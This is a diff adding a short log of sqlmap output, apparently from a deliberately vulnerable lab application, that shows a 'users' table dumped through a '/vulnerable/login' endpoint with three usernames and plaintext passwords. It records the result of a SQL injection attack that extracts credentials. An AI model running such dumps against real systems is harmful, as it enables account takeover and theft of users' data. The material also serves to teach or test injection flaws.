@@ -1,0 +1,10 @@
+=== sqlmap --dump -T users (przez /vulnerable/login) ===
+[3 entries]
++----+--------------------+----------+
+| id | password           | username |
++----+--------------------+----------+
+| 1  | SuperTajneHaslo123 | admin    |
+| 2  | jan1234            | jan      |
+| 3  | qwerty             | anna     |
++----+--------------------+----------+
+
